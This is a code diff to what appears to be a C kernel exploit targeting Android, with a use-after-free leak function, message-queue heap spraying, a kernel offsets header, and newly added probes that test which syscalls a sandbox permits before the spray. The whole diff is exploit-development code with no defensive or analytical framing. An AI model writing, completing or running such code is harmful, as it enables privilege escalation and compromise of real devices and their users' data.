@@ -9,16 +9,52 @@
 #include <sys/ipc.h>
 #include <sys/msg.h>
 #include <sys/wait.h>
+#include <sys/socket.h>
+#include <sys/xattr.h>
+#include <linux/filter.h>
+#include <fcntl.h>
 #include <time.h>
 #include <unistd.h>
 #include "text_offsets.h"
 
-#define NQ      32
+#define NQ      8
 #define PL      0x1a0
 #define NODE_PL (0x120 - 0x30)
 #define ROUNDS  8
 #define ROUNDS_OUTER 2
 #define P(...) do { char _b[160]; int _n = snprintf(_b, sizeof _b, __VA_ARGS__); if (_n > 0) write(1, _b, _n < (int)sizeof _b ? _n : (int)sizeof _b); } while (0)
+
+static void onsig(int s)
+{
+	char b[32];
+	int n = snprintf(b, sizeof b, "98260: SIG %d\n", s);
+	write(1, b, n);
+	_exit(9);
+}
+
+static void probe(void)
+{
+	struct sock_filter code[1] = { BPF_STMT(BPF_RET | BPF_K, 0xffff) };
+	struct sock_fprog prog = { 1, code };
+	int fd, r;
+
+	errno = 0; r = msgget(IPC_PRIVATE, 0600 | IPC_CREAT);
+	P("probe msgget=%d e=%d\n", r, errno);
+	errno = 0; r = setxattr("/data/local/tmp", "user.df2", "A", 1, 0);
+	P("probe setxattr=%d e=%d\n", r, errno);
+	errno = 0; fd = socket(AF_INET, SOCK_DGRAM, 0);
+	P("probe socket=%d e=%d\n", fd, errno);
+	if (fd >= 0) {
+		errno = 0;
+		r = setsockopt(fd, SOL_SOCKET, SO_ATTACH_FILTER, &prog, sizeof prog);
+		P("probe bpf=%d e=%d\n", r, errno);
+		close(fd);
+	}
+	errno = 0;
+	r = (int)syscall(SYS_mq_open, "df2q", O_CREAT | O_RDWR, 0600, NULL);
+	P("probe mq=%d e=%d\n", r, errno);
+	if (r >= 0) syscall(SYS_mq_unlink, "df2q");
+}
 
 struct mb { long t; unsigned char m[PL]; };
 static int q[NQ];
@@ -120,7 +156,9 @@ uint64_t uaf_leak_base(void)
 
 	P("98260: malloc %p\n", (void *)out);
 	if (!out) return 0;
+	signal(SIGSYS, onsig); signal(SIGSEGV, onsig); signal(SIGBUS, onsig);
 	P("98260: uaf v2 enter\n");
+	probe();
 	rc = spray_open();
 	P("98260: spray %s\n", rc ? strerror(errno) : "ready");
 	if (rc) return 0;
